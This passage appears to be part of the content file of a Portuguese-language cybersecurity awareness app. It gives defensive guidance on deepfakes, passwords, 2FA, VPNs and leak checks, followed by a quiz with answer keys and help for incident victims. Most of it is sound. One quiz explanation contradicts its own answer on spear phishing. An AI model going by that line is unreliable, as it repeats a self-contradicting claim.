-                        WHATSAPP ENVIA CÓDIGO DE VERIFICAÇÃO PARA VÍTIMA (SMS)
-                                   |
-                                   V
-                        ATACANTE <--- ENGENHARIA SOCIAL ---> VÍTIMA (Pede o Código)
-                                   |
-                                   V
-                        VÍTIMA ENVIA CÓDIGO PARA ATACANTE
-                                   |
-                                   V
-                        ATACANTE ATIVA WHATSAPP DA VÍTIMA EM SEU APARELHO
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "7. Ataques de Deepfake e Desinformação",
-                        content: `
-                        **Explicação:** Deepfake é uma técnica de IA que cria vídeos ou áudios falsos, mas realistas, de pessoas dizendo ou fazendo coisas que nunca fizeram. Desinformação é a disseminação intencional de informações falsas.
-                        **Exemplo Prático (Conceitual):** Um vídeo de um político dizendo algo controverso que ele nunca disse, criado por IA.
-                        **Modo de Defesa Exato:**
-                        * Desconfie de conteúdos muito chocantes ou sensacionalistas.
-                        * Verifique a fonte e a credibilidade.
-                        * Procure por sinais de manipulação (movimentos estranhos, iluminação inconsistente, áudio robotizado).
-                        * Use ferramentas de verificação de fatos.
-
-                        ---
-
-                        ### Ações Práticas para Identificar Deepfakes e Desinformação:
-
-                        1.  **Verifique a Fonte:**
-                            * Quem postou o conteúdo? É uma fonte conhecida e confiável? Sites de notícias legítimos ou perfis verificados?
-                        2.  **Procure por Sinais de Manipulação Visual/Auditiva:**
-                            * **Deepfake de Vídeo:** Observe se há movimentos faciais ou corporais estranhos, iluminação inconsistente, piscadas anormais, ou sincronização labial imperfeita.
-                            * **Deepfake de Áudio:** Preste atenção a vozes que soam robóticas, com pausas estranhas, ou entonação incomum.
-                        3.  **Cruze Informações:**
-                            * Verifique se a mesma informação está sendo reportada por outras fontes de notícias confiáveis. Se apenas uma fonte duvidosa está divulgando, desconfie.
-                        4.  **Usar Ferramentas de Verificação de Fatos:**
-                            * Sites como Aos Fatos, Lupa, ou agências de checagem de fatos podem ajudar a verificar a veracidade de conteúdos.
-
-                        ### Diagrama de Detecção de Deepfake:
-
-                        (Image of Detecção de Deepfake)
-
-                        \`\`\`
-                        CONTEÚDO (Vídeo/Áudio/Texto)
-                                   |
-                                   V
-                        1. VERIFICAR FONTE
-                                   |
-                                   V
-                        2. PROCURAR SINAIS DE MANIPULAÇÃO (Visual/Auditivo)
-                                   |
-                                   V
-                        3. CRUZAR INFORMAÇÕES (Outras Fontes)
-                                   |
-                                   V
-                        4. USAR FERRAMENTAS DE VERIFICAÇÃO DE FATOS
-                                   |
-                                   V
-                        CONTEÚDO LEGÍTIMO? --> SIM (OK)
-                                   |
-                                   V
-                                   NÃO
-                                   |
-                                   V
-                        DENUNCIAR / NÃO COMPARTILHAR
-                        \`\`\`
-                        `
-                    }
-                ]
-            },
-            defense_techniques_module: {
-                title: "🛡️ Como se Proteger: Técnicas de Defesa Rápida",
-                defenses: [
-                    {
-                        title: "1. Como Criar Senhas Seguras",
-                        content: `
-                        **Regras de Ouro:**
-                        * **Comprimento:** Mínimo de 12-16 caracteres. Quanto mais longa, melhor.
-                        * **Complexidade:** Misture letras maiúsculas e minúsculas, números e símbolos.
-                        * **Exclusividade:** Use uma senha diferente para cada conta importante.
-                        * **Evite:** Informações pessoais (nome, data de nascimento), palavras de dicionário, sequências óbvias (123456, qwerty).
-                        * **Gerenciador de Senhas:** Use um (LastPass, Bitwarden, 1Password) para criar e armazenar senhas complexas de forma segura.
-
-                        **Exemplo:** \`Minha_Senha_F0rt3!2024\` (ruim) vs. \`C0m0EuG0st0DeC1berSegur@nca!\` (boa)
-
-                        ---
-
-                        ### Ações Práticas para Criar Senhas Fortes:
-
-                        1.  **Use o Gerador de Senhas do CyberGuard:**
-                            * Vá para o módulo "Gerador de Senhas" e use a ferramenta para criar senhas aleatórias e complexas.
-                        2.  **Pense em Frases-Senha:**
-                            * Crie uma frase longa e fácil de lembrar, mas difícil de adivinhar, e use as primeiras letras ou uma variação. Ex: "Eu Amo Café Preto As 8 Da Manhã!" -> \`EACp@8DM!\`
-                        3.  **Nunca Reutilize Senhas:**
-                            * Para cada serviço online, use uma senha única. Isso impede que o comprometimento de uma conta afete as outras.
-                        4.  **Use um Gerenciador de Senhas:**
-                            * Instale um gerenciador de senhas (ex: Bitwarden, LastPass, 1Password). Ele irá gerar, armazenar e preencher suas senhas de forma criptografada e segura.
-
-                        ### Diagrama de Construção de Senha Forte:
-
-                        (Image of Construção de Senha Forte)
-
-                        \`\`\`
-                        SENHA FRACA (Curta, Comum, Pessoal)
-                                   |
-                                   V
-                        ADICIONAR COMPRIMENTO (12+ caracteres)
-                                   |
-                                   V
-                        ADICIONAR COMPLEXIDADE (Maiúsculas, Números, Símbolos)
-                                   |
-                                   V
-                        TORNAR ÚNICA (Não Reutilizar)
-                                   |
-                                   V
-                        SENHA FORTE (Segura e Resistente)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "2. Como Configurar Autenticação de Dois Fatores (2FA)",
-                        content: `
-                        **O que é 2FA?** É uma camada extra de segurança. Além da senha, você precisa de um segundo "fator" para fazer login (algo que você tem, como um código no celular).
-
-                        **Tipos Comuns:**
-                        * **SMS:** Código enviado por mensagem de texto (menos seguro).
-                        * **App Autenticador:** Google Authenticator, Authy (mais seguro).
-                        * **Chave de Segurança Física:** Hardware USB (mais seguro).
-
-                        **Passo a Passo (Geral):**
-                        1.  Acesse as configurações de segurança da sua conta (Google, Facebook, Instagram, Banco).
-                        2.  Procure por "Autenticação de Dois Fatores", "Verificação em Duas Etapas" ou "2FA".
-                        3.  Siga as instruções para ativar e escolher o método (geralmente o app autenticador é o mais recomendado).
-                        4.  Guarde os códigos de recuperação em local seguro.
-
-                        ---
-
-                        ### Ações Práticas para Configurar 2FA:
-
-                        1.  **Escolha um App Autenticador:**
-                            * Baixe e instale um aplicativo autenticador no seu smartphone (ex: Google Authenticator, Authy, Microsoft Authenticator).
-                        2.  **Acesse as Configurações de Segurança da Conta:**
-                            * Em cada serviço (Google, Facebook, Instagram, Twitter, seu banco online, etc.), vá para as configurações de segurança ou privacidade.
-                            * Procure por opções como "Autenticação de Dois Fatores", "Verificação em Duas Etapas" ou "Login de Segurança".
-                        3.  **Ative e Vincule o App:**
-                            * O serviço geralmente exibirá um QR Code. Abra seu app autenticador e escaneie o QR Code. Isso vinculará o serviço ao seu app, que começará a gerar códigos de 6 dígitos que mudam a cada 30-60 segundos.
-                        4.  **Guarde os Códigos de Recuperação:**
-                            * Após a configuração, o serviço fornecerá códigos de recuperação. Salve-os em um local seguro (não no mesmo dispositivo) para caso perca o acesso ao seu app autenticador.
-
-                        ### Diagrama de Fluxo de Autenticação 2FA:
-
-                        (Image of Fluxo de Autenticação 2FA)
-
-                        \`\`\`
-                        USUÁRIO (Tenta fazer Login)
-                                   |
-                                   V
-                        1. INSERE SENHA
-                                   |
-                                   V
-                        2. SERVIÇO SOLICITA SEGUNDO FATOR
-                                   |
-                                   V
-                        USUÁRIO (Pega Código do App Autenticador / SMS / Chave Física)
-                                   |
-                                   V
-                        3. INSERE CÓDIGO
-                                   |
-                                   V
-                        ACESSO CONCEDIDO (Se Ambos Fatores Corretos)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "3. Ferramentas de Detecção de Invasões",
-                        content: `
-                        **O que são?** São softwares que monitoram seu sistema ou rede em busca de atividades suspeitas que possam indicar uma invasão.
-
-                        **Para Usuários:**
-                        * **Antivírus/Antimalware:** Detecta e remove ameaças conhecidas.
-                        * **Firewall:** Controla o tráfego de rede, bloqueando acessos não autorizados.
-                        * **Monitor de Atividade:** Verifique o gerenciador de tarefas (Windows) ou monitor de atividade (macOS) para processos desconhecidos.
-
-                        **Para Empresas:**
-                        * **IDS/IPS (Intrusion Detection/Prevention Systems):** Detectam e/ou bloqueiam atividades maliciosas na rede.
-                        * **SIEM (Security Information and Event Management):** Coleta e analisa logs de segurança.
-
-                        ---
-
-                        ### Ações Práticas com Ferramentas de Detecção:
-
-                        1.  **Manter Antivírus Ativo e Atualizado:**
-                            * Certifique-se de que seu antivírus (ex: Windows Defender, Avast, Bitdefender) esteja sempre ligado e com as definições de vírus atualizadas.
-                            * Programe varreduras completas regularmente.
-                        2.  **Verificar Logs do Firewall:**
-                            * No Windows, você pode acessar o "Firewall do Windows com Segurança Avançada" para ver os logs de conexões bloqueadas ou permitidas.
-                        3.  **Monitorar Processos Suspeitos:**
-                            * **Windows:** Abra o "Gerenciador de Tarefas" (\`Ctrl+Shift+Esc\`) e vá para a aba "Processos". Procure por processos com nomes estranhos, alto consumo de CPU/memória sem motivo, ou que você não reconhece. Pesquise no Google por nomes desconhecidos.
-                            * **macOS:** Abra o "Monitor de Atividade" (em Aplicativos > Utilitários).
-                        4.  **Analisar Tráfego de Rede (Avançado):**
-                            * Ferramentas como o Wireshark (para usuários avançados) podem ser usadas para monitorar o tráfego de rede e identificar atividades incomuns.
-
-                        ### Diagrama de Detecção de Ameaças:
-
-                        (Image of Detecção de Ameaças)
-
-                        \`\`\`
-                        SISTEMA (PC/Rede)
-                                   |
-                                   V
-                        MONITORAMENTO (Antivírus, Firewall, Logs, Processos)
-                                   |
-                                   V
-                        DETECÇÃO DE ATIVIDADE SUSPEITA
-                                   |
-                                   V
-                        ALERTA DE SEGURANÇA
-                                   |
-                                   V
-                        INVESTIGAÇÃO / RESPOSTA (Remover Malware, Bloquear IP)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "4. Aplicativos Confiáveis de VPN",
-                        content: `
-                        **O que é VPN?** Uma Rede Privada Virtual (VPN) cria uma conexão segura e criptografada pela internet, protegendo seus dados e sua privacidade.
-
-                        **Quando Usar:**
-                        * Ao usar Wi-Fi pública.
-                        * Para acessar conteúdo restrito geograficamente.
-                        * Para proteger sua privacidade online.
-
-                        **VPNs Confiáveis (Exemplos, pesquise sempre):**
-                        * NordVPN
-                        * ExpressVPN
-                        * ProtonVPN
-                        * Surfshark
-
-                        **Importante:** Evite VPNs gratuitas, pois muitas podem coletar e vender seus dados.
-
-                        ---
-
-                        ### Ações Práticas para Usar uma VPN:
-
-                        1.  **Escolha uma VPN Confiável:**
-                            * Pesquise e selecione um provedor de VPN pago e com boa reputação (ex: NordVPN, ExpressVPN, ProtonVPN). Evite VPNs gratuitas.
-                        2.  **Instale o Aplicativo da VPN:**
-                            * Baixe e instale o aplicativo oficial da VPN no seu computador (Windows, macOS, Linux) e/o smartphone (Android, iOS).
-                        3.  **Conecte-se a um Servidor:**
-                            * Abra o aplicativo da VPN e escolha um servidor para se conectar. Geralmente, você escolhe um servidor próximo para melhor velocidade ou um em outro país para acessar conteúdo restrito.
-                        4.  **Verifique a Conexão:**
-                            * Após conectar, o aplicativo geralmente indicará que você está protegido. Você pode verificar seu endereço IP público em sites como "What Is My IP" para confirmar que ele mudou.
-
-                        ### Diagrama de Conexão VPN:
-
-                        (Image of Conexão VPN)
-
-                        \`\`\`
-                        SEU DISPOSITIVO (PC/Celular)
-                                   |
-                                   V
-                        CONEXÃO À INTERNET (Wi-Fi Pública, Dados Móveis)
-                                   |
-                                   V
-                        TÚNEL CRIPTOGRAFADO (VPN Ativa)
-                                   |
-                                   V
-                        SERVIDOR VPN (Em outro local)
-                                   |
-                                   V
-                        INTERNET (Navegação Segura e Privada)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "5. Verificação de Vazamentos de Dados",
-                        content: `
-                        **O que é?** Ferramentas que verificam se seus dados (e-mail, senha) foram expostos em vazamentos de segurança de sites ou serviços.
-
-                        **Como Verificar:**
-                        * **Have I Been Pwned (HIBP):** Acesse \`https://haveibeenpwned.com/\` e digite seu e-mail. Ele mostrará se seu e-mail foi encontrado em algum vazamento.
-                        * **Monitoramento de Credenciais:** Alguns gerenciadores de senhas ou serviços de segurança oferecem monitoramento de vazamentos.
-
-                        **O que Fazer se Seus Dados Vazaram:**
-                        * Mude a senha da conta afetada imediatamente.
-                        * Mude a senha em qualquer outro lugar onde você usou a mesma senha.
-                        * Ative 2FA.
-                        * Fique atento a e-mails de phishing direcionados.
-
-                        ---
-
-                        ### Ações Práticas para Verificar Vazamentos:
-
-                        1.  **Acesse o Have I Been Pwned (HIBP):**
-                            * Abra seu navegador e vá para [https://haveibeenpwned.com/](https://haveibeenpwned.com/).
-                            * Na caixa de busca, digite seu endereço de e-mail e clique em "pwned?".
-                        2.  **Analise os Resultados:**
-                            * Se aparecer "Oh no — pwned!", significa que seu e-mail foi encontrado em um ou mais vazamentos de dados. O site listará quais serviços foram comprometidos e que tipo de dados vazaram.
-                            * Se aparecer "Good news — no pwnage found!", seu e-mail não foi encontrado nos vazamentos conhecidos pelo HIBP.
-                        3.  **Aja Imediatamente se Houver Vazamento:**
-                            * Para cada serviço listado como comprometido, **mude sua senha imediatamente**.
-                            * Se você reutilizou a mesma senha em outros lugares, mude-a também nessas contas.
-                            * Ative a autenticação de dois fatores (2FA) em todas as contas possíveis.
-                            * Fique atento a possíveis e-mails de phishing ou tentativas de golpe direcionadas, pois seus dados podem estar sendo usados.
-
-                        ### Diagrama de Fluxo de Verificação de Vazamento:
-
-                        (Image of Verificação de Vazamento)
-
-                        \`\`\`
-                        USUÁRIO (Suspeita de Vazamento)
-                                   |
-                                   V
-                        ACESSA HAVE I BEEN PWNED
-                                   |
-                                   V
-                        DIGITA E-MAIL / CLICA EM "PWNED?"
-                                   |
-                                   V
-                        RESULTADO: VAZAMENTO ENCONTRADO? --> SIM
-                                   |
-                                   V
-                        AÇÕES: MUDAR SENHAS, ATIVAR 2FA, MONITORAR
-                                   |
-                                   V
-                                   NÃO
-                                   |
-                                   V
-                        CONTINUAR MONITORANDO
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "6. Práticas Diárias de Blindagem Digital",
-                        content: `
-                        **Hábitos Essenciais:**
-                        * **Atualizações:** Mantenha seu sistema operacional, navegadores e todos os aplicativos sempre atualizados.
-                        * **Cuidado com Clicks:** Pense duas vezes antes de clicar em links ou abrir anexos.
-                        * **Senhas Fortes:** Use senhas únicas e complexas para cada conta.
-                        * **2FA:** Ative sempre que possível.
-                        * **Backups:** Faça backups regulares dos seus dados importantes.
-                        * **Privacidade:** Revise as configurações de privacidade em redes sociais e apps.
-                        * **Wi-Fi Pública:** Use VPN.
-                        * **Desconfie:** Se algo parece bom demais para ser verdade, provavelmente é golpe.
-
-                        ---
-
-                        ### Ações Práticas Diárias:
-
-                        1.  **Verificar Atualizações Diariamente/Semanalmente:**
-                            * Configure seu sistema operacional e aplicativos para atualizações automáticas.
-                            * Verifique manualmente as atualizações importantes.
-                        2.  **Pensar Antes de Clicar:**
-                            * Sempre passe o mouse sobre links ou segure o dedo em links no celular para ver a URL completa antes de clicar.
-                            * Desconfie de e-mails, SMS ou mensagens de redes sociais com senso de urgência ou ofertas "boas demais".
-                        3.  **Usar Gerenciador de Senhas:**
-                            * Adote um gerenciador de senhas para gerar e armazenar senhas complexas e únicas para cada serviço.
-                        4.  **Revisar Configurações de Privacidade:**
-                            * Periodicamente, revise as configurações de privacidade em suas redes sociais, e-mail e outros serviços para garantir que apenas quem você deseja tenha acesso às suas informações.
-                        5.  **Fazer Backups Programados:**
-                            * Configure seu computador para fazer backups automáticos em um disco externo ou serviço de nuvem.
-
-                        ### Diagrama de Hábitos de Segurança Diários:
-
-                        (Image of Hábitos de Segurança)
-
-                        \`\`\`
-                        ROTINA DIÁRIA
-                                   |
-                                   V
-                        1. ATUALIZAR SOFTWARES
-                                   |
-                                   V
-                        2. PENSAR ANTES DE CLICAR
-                                   |
-                                   V
-                        3. USAR SENHAS FORTES + 2FA
-                                   |
-                                   V
-                        4. FAZER BACKUPS
-                                   |
-                                   V
-                        5. REVISAR PRIVACIDADE
-                                   |
-                                   V
-                        VIDA DIGITAL MAIS SEGURA
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "7. Como Saber se Estão Te Espionando no WhatsApp/Instagram",
-                        content: `
-                        **Sinais de Alerta:**
-                        * **Mensagens Lidas:** Mensagens que você não abriu aparecem como lidas.
-                        * **Sessões Ativas Desconhecidas:** Verifique "Aparelhos Conectados" (WhatsApp Web/Desktop) ou "Sessões Ativas" (Instagram).
-                        * **Bateria/Dados:** Consumo excessivo de bateria ou dados sem motivo.
-                        * **Mensagens Estranhas:** Seus contatos recebem mensagens estranhas suas.
-                        * **Apps Desconhecidos:** Aplicativos que você não instalou.
-
-                        **O que Fazer:**
-                        1.  **Desconecte todas as sessões:** No WhatsApp, vá em "Aparelhos Conectados" e deslogue de tudo. No Instagram, vá em "Configurações e privacidade" -> "Central de Contas" -> "Senha e segurança" -> "Onde você fez login".
-                        2.  **Mude sua senha imediatamente.**
-                        3.  **Ative a verificação em duas etapas** no WhatsApp e Instagram.
-                        4.  **Desinstale apps suspeitos.**
-                        5.  **Faça uma varredura com antivírus.**
-
-                        ---
-
-                        ### Ações Práticas para Verificar e Proteger WhatsApp/Instagram:
-
-                        1.  **Verificar Sessões Ativas:**
-                            * **WhatsApp:** Abra o WhatsApp > "Configurações" (ou 3 pontinhos) > "Aparelhos Conectados". Desconecte qualquer sessão que você não reconheça.
-                            * **Instagram:** Vá para seu perfil > Menu (3 linhas) > "Configurações e privacidade" > "Central de Contas" > "Senha e segurança" > "Onde você fez login". Revise as sessões e deslogue de qualquer uma desconhecida.
-                        2.  **Mudar Senha:**
-                            * Mude sua senha do WhatsApp e Instagram para uma senha forte e única.
-                        3.  **Ativar Verificação em Duas Etapas (2FA):**
-                            * **WhatsApp:** "Configurações" > "Conta" > "Verificação em duas etapas" > "Ativar". Crie um PIN de 6 dígitos.
-                            * **Instagram:** "Configurações e privacidade" > "Central de Contas" > "Senha e segurança" > "Autenticação de dois fatores". Ative e escolha um método (app autenticador é o mais seguro).
-                        4.  **Revisar Apps Conectados (Instagram):**
-                            * No Instagram, em "Central de Contas" > "Senha e segurança" > "Aplicativos e sites". Remova o acesso de apps que você não usa ou não confia.
-
-                        ### Diagrama de Verificação de Contas Sociais:
-
-                        (Image of Verificação de Contas Sociais)
-
-                        \`\`\`
-                        SUSPEITA DE ESPIONAGEM (Sinais de Alerta)
-                                   |
-                                   V
-                        1. VERIFICAR SESSÕES ATIVAS (WhatsApp Web, Instagram Login)
-                                   |
-                                   V
-                        2. MUDAR SENHA IMEDIATAMENTE
-                                   |
-                                   V
-                        3. ATIVAR 2FA (Verificação em Duas Etapas)
-                                   |
-                                   V
-                        4. REVISAR APPS CONECTADOS
-                                   |
-                                   V
-                        CONTA SEGURA
-                        \`\`\`
-                        `
-                    }
-                ]
-            },
-            password_generator_module: {
-                title: "🔑 Gerador de Senhas Fortes"
-                // Content generated dynamically
-            },
-            quiz_module: {
-                title: "🏆 Quizzes: Desafie seu Conhecimento!",
-                questions: [
-                    {
-                        question: "Qual o principal objetivo de um ataque de Phishing?",
-                        options: ["A. Bloquear seu computador", "B. Roubar informações confidenciais", "C. Aumentar a velocidade da sua internet", "D. Instalar um novo sistema operacional"],
-                        correctAnswer: "B",
-                        points: 10,
-                        explanation: "O phishing visa enganar as vítimas para que revelem dados sensíveis como senhas e informações bancárias.",
-                        wrong_explanation: {
-                            "A": "Bloquear o computador é mais característico de ransomware.",
-                            "C": "Aumentar a velocidade da internet não é um objetivo de ataque cibernético.",
-                            "D": "Instalar um novo sistema operacional não é o objetivo principal do phishing."
-                        }
-                    },
-                    {
-                        question: "O que é um 'Malware'?",
-                        options: ["A. Um software de edição de fotos", "B. Um tipo de hardware de rede", "C. Um software malicioso", "D. Um programa para otimizar o computador"],
-                        correctAnswer: "C",
-                        points: 10,
-                        explanation: "Malware é um termo genérico para qualquer software desenvolvido para causar dano, operar sem permissão ou obter acesso não autorizado a um sistema.",
-                        wrong_explanation: {
-                            "A": "Software de edição de fotos é um programa legítimo.",
-                            "B": "Hardware de rede são componentes físicos, não software.",
-                            "D": "Programas de otimização são projetados para melhorar o desempenho, não para serem maliciosos."
-                        }
-                    },
-                    {
-                        question: "Qual a melhor forma de se proteger contra Ransomware?",
-                        options: ["A. Clicar em todos os links suspeitos", "B. Manter o sistema e antivírus desatualizados", "C. Fazer backups regulares dos seus dados", "D. Compartilhar suas senhas com desconhecidos"],
-                        correctAnswer: "C",
-                        points: 10,
-                        explanation: "Fazer backups regulares e mantê-los offline é a defesa mais eficaz contra ransomware, pois permite restaurar seus arquivos sem pagar o resgate.",
-                        wrong_explanation: {
-                            "A": "Clicar em links suspeitos é uma forma comum de ser infectado por ransomware.",
-                            "B": "Sistemas e antivírus desatualizados são vulneráveis a ataques, incluindo ransomware.",
-                            "D": "Compartilhar senhas compromete sua segurança e não protege contra ransomware."
-                        }
-                    },
-                    {
-                        question: "O que significa 2FA?",
-                        options: ["A. Firewall de Acesso Duplo", "B. Autenticação de Dois Fatores", "C. Formato de Arquivo Avançado", "D. Ferramenta de Análise Forense"],
-                        correctAnswer: "B",
-                        points: 10,
-                        explanation: "2FA (Autenticação de Dois Fatores) é um método de segurança que exige duas formas diferentes de identificação para verificar a identidade de um usuário.",
-                        wrong_explanation: {
-                            "A": "Firewall de Acesso Duplo não é um termo padrão em cibersegurança.",
-                            "C": "Formato de Arquivo Avançado não tem relação com segurança de autenticação.",
-                            "D": "Ferramenta de Análise Forense é usada para investigar incidentes, não para autenticação."
-                        }
-                    },
-                    {
-                        question: "Qual destes é um sinal comum de e-mail de phishing?",
-                        options: [
-                            "A. Saudação genérica como 'Prezado cliente'",
-                            "B. Links com URLs estranhas",
-                            "C. Sensação de urgência",
-                            "D. Todas as alternativas"
-                        ],
-                        correctAnswer: "D",
-                        points: 10,
-                        explanation: "E-mails de phishing frequentemente usam saudações genéricas, URLs falsas e criam urgência para induzir a vítima a agir sem pensar.",
-                        wrong_explanation: {
-                            "A": "É um sinal, mas não o único. Phishing geralmente combina vários sinais.",
-                            "B": "Links suspeitos são um forte indicador, mas outros elementos também são importantes.",
-                            "C": "A urgência é uma tática comum para manipular, mas deve ser observada em conjunto com outros sinais."
-                        }
-                    },
-                    {
-                        question: "O que significa 'engenharia social' em cibersegurança?",
-                        options: [
-                            "A. Projetar softwares sociais",
-                            "B. Manipulação psicológica para obter informações",
-                            "C. Construção de redes sociais seguras",
-                            "D. Estudo do comportamento de hackers"
-                        ],
-                        correctAnswer: "B",
-                        points: 10,
-                        explanation: "Engenharia social é a técnica de manipular pessoas para que elas revelem informações confidenciais ou realizem ações que comprometam a segurança.",
-                        wrong_explanation: {
-                            "A": "Projetar softwares sociais é sobre desenvolvimento de aplicativos.",
-                            "C": "Construir redes sociais seguras é uma medida de defesa.",
-                            "D": "Estudar o comportamento de hackers é uma área de pesquisa, não a definição de engenharia social."
-                        }
-                    },
-                    {
-                        question: "Qual a principal diferença entre phishing e spear phishing?",
-                        options: [
-                            "A. Phishing usa e-mail, spear phishing usa SMS",
-                            "B. Phishing é genérico, spear phishing é direcionado a um indivíduo ou grupo",
-                            "C. Phishing é para senhas, spear phishing é para dados bancários",
-                            "D. Não há diferença, são sinônimos"
-                        ],
-                        correctAnswer: "B",
-                        points: 10,
-                        explanation: "Spear phishing é um ataque de phishing mais sofisticado e direcionado a um alvo específico, enquanto o phishing tradicional é mais amplo.",
-                        wrong_explanation: {
-                            "A": "Ambos podem usar e-mail ou SMS; a diferença está no direcionamento.",
-                            "C": "Ambos visam roubar qualquer tipo de informação sensível.",
-                            "D": "Não há uma distinção clara no nível de personalização do ataque."
-                        }
-                    },
-                    {
-                        question: "Qual tipo de malware criptografa os arquivos da vítima e exige resgate?",
-                        options: [
-                            "A. Vírus",
-                            "B. Worm",
-                            "C. Ransomware",
-                            "D. Spyware"
-                        ],
-                        correctAnswer: "C",
-                        points: 10,
-                        explanation: "Ransomware é o malware que bloqueia o acesso a arquivos ou sistemas e exige um pagamento para liberá-los.",
-                        wrong_explanation: {
-                            "A": "Vírus se replicam, mas não necessariamente criptografam para resgate.",
-                            "B": "Worms se espalham, mas não têm como objetivo principal a criptografia para resgate.",
-                            "D": "Spyware monitora, mas não criptografa arquivos."
-                        }
-                    },
-                    {
-                        question: "O que é um 'keylogger'?",
-                        options: [
-                            "A. Um programa que registra as teclas digitadas",
-                            "B. Um tipo de criptografia",
-                            "C. Um software para otimização de teclado",
-                            "D. Um dispositivo de armazenamento de chaves"
-                        ],
-                        correctAnswer: "A",
-                        points: 10,
-                        explanation: "Um keylogger é um software ou hardware que grava todas as teclas digitadas pelo usuário, permitindo que atacantes capturem informações confidenciais.",
-                        wrong_explanation: {
-                            "B": "Criptografia é um método de proteção de dados.",
-                            "C": "Software de otimização de teclado não tem relação com espionagem.",
-                            "D": "Dispositivo de armazenamento de chaves é um hardware para guardar senhas."
-                        }
-                    },
-                    {
-                        question: "Qual a importância de manter seu software atualizado?",
-                        options: [
-                            "A. Para ter novas funcionalidades",
-                            "B. Para corrigir falhas de segurança",
-                            "C. Para melhorar a estética do sistema",
-                            "D. Para ocupar mais espaço no disco"
-                        ],
-                        correctAnswer: "B",
-                        points: 10,
-                        explanation: "Atualizações de software frequentemente incluem patches de segurança que corrigem vulnerabilidades, protegendo o sistema contra ataques.",
-                        wrong_explanation: {
-                            "A": "Novas funcionalidades são um benefício secundário, a segurança é primordial.",
-                            "C": "Melhorias estéticas não são o principal objetivo das atualizações de segurança.",
-                            "D": "Ocupar mais espaço não é uma importância, mas uma possível consequência."
-                        }
-                    }
-                ]
-            },
-            report_module: {
-                title: "🚨 Denúncias e Ajuda: Sofreu um Ataque?",
-                guidanceOptions: {
-                    "phishing": `
-                    **Incidente de Phishing:**
-                    1.  Não clique em links ou abra anexos suspeitos.
-                    2.  Não forneça informações pessoais ou financeiras.
-                    3.  Exclua o e-mail/mensagem.
-                    4.  Se clicou, mude suas senhas imediatamente, especialmente de contas importantes (e-mail, banco).
-                    5.  Monitore suas contas bancárias e cartões de crédito para atividades suspeitas.
-                    `,
-                    "invasao de conta": `
-                    **Invasão de Conta:**
-                    1.  Tente redefinir a senha imediatamente.
-                    2.  Se não conseguir, entre em contato com o suporte do serviço (e-mail, rede social, banco).
-                    3.  Verifique a atividade recente da conta para identificar ações não autorizadas.
-                    4.  Ative a autenticação de dois fatores (2FA) em todas as suas contas.
-                    5.  Faça uma varredura completa no seu dispositivo com um antivírus.
-                    `,
-                    "ransomware": `
-                    **Ataque de Ransomware:**
-                    1.  **Não pague o resgate!** Não há garantia de que seus arquivos serão restaurados.
-                    2.  Desconecte o dispositivo da internet imediatamente para evitar que o malware se espalhe.
-                    3.  Use um antivírus para tentar remover o ransomware.
-                    4.  Se tiver backups, restaure seus arquivos a partir deles.
-                    5.  Considere procurar um especialista em segurança cibernética.
-                    `,
-                    "virus": `
-                    **Infecção por Vírus/Malware:**
-                    1.  Execute uma varredura completa com um antivírus atualizado.
-                    2.  Se o antivírus encontrar ameaças, siga as instruções para removê-las.
-                    3.  Mantenha seu sistema operacional e todos os softwares atualizados.
-                    4.  Evite baixar arquivos de fontes não confiáveis.
-                    5.  Se o problema persistir, procure um técnico.
-                    `,
-                    "geral": `
-                    **Orientação Geral:**
-                    Parece que você sofreu um incidente de segurança.
-                    1.  Mantenha a calma e não entre em pânico.
-                    2.  Documente tudo o que você sabe sobre o incidente (data, hora, o que aconteceu).
-                    3.  Não exclua evidências.
-                    4.  Se for um crime, considere contatar as autoridades policiais.
-                    5.  Mantenha seus softwares e sistemas atualizados.
-                    6.  Use senhas fortes e autenticação de dois fatores.
-                    `
-                }
-            },
-            real_stories_module: {
-                title: "📢 Relatos Reais - O que Sofri na Internet",
-                stories: [
-                    { type: "Phishing", content: "Fui enganado por um e-mail falso do banco e quase perdi minhas economias. Aprendi a sempre verificar a URL!", anonymous: true },
-                    { type: "Clonagem de WhatsApp", content: "Meu WhatsApp foi clonado por um golpista que se passou por um amigo pedindo um código. Mudei minha senha e ativei 2FA.", anonymous: false, author: "Maria S." },
-                    { type: "Ransomware", content: "Meus arquivos foram criptografados por um ransomware. Felizmente, tinha backup e consegui restaurar tudo sem pagar.", anonymous: true },
-                    { type: "Engenharia Social", content: "Recebi uma ligação de um falso suporte técnico que tentou me convencer a instalar um software. Desconfiei e desliguei.", anonymous: false, author: "João P." }
-                ]
-            },
-            useful_resources_module: {
-                title: "🔗 Recursos Úteis: Ferramentas e Conhecimento",
-                resources: [
-                    {
-                        name: "VirusTotal",
-                        url: "https://www.virustotal.com/gui/home/upload",
-                        description: "Uma plataforma online gratuita que analisa arquivos e URLs suspeitas para detectar malware e outras ameaças. Ele usa múltiplos motores de antivírus e ferramentas de análise para fornecer um relatório abrangente.",
-                        example: "Você recebeu um e-mail com um anexo estranho ou um link para um site que parece duvidoso. Em vez de clicar diretamente, você pode copiar o link ou fazer o upload do anexo no VirusTotal. Ele vai escanear o item com dezenas de antivírus e te dizer se é seguro ou malicioso."
-                    },
-                    {
-                        name: "MITRE ATT&CK",
-                        url: "https://attack.mitre.org/",
-                        description: "Uma base de conhecimento globalmente acessível de táticas e técnicas de adversários baseadas em observações do mundo real. É como um 'manual' de como os atacantes operam.",
-                        example: "Você ouviu falar de um ataque de 'ransomware' e quer entender as etapas que um cibercriminoso usaria para executá-lo. Você pode navegar no MITRE ATT&CK para ver as 'táticas' (o porquê) e 'técnicas' (o como) que os atacantes usam, como 'Engenharia Social' para acesso inicial ou 'Criptografia de Dados' para o ransomware em si. Isso ajuda a entender a mentalidade do atacante e a planejar suas defesas."
-                    },
-                    {
-                        name: "Phishing.org",
-                        url: "https://www.phishing.org/",
-                        description: "Um recurso abrangente dedicado a educar o público sobre phishing. Ele oferece definições, exemplos de ataques, estatísticas e dicas sobre como reconhecer e evitar ser vítima de golpes de phishing.",
-                        example: "Você quer se aprofundar no tema de phishing e entender as últimas táticas usadas pelos golpistas. O Phishing.org é um excelente ponto de partida para se manter atualizado sobre as ameaças e aprender a se proteger de forma eficaz.",
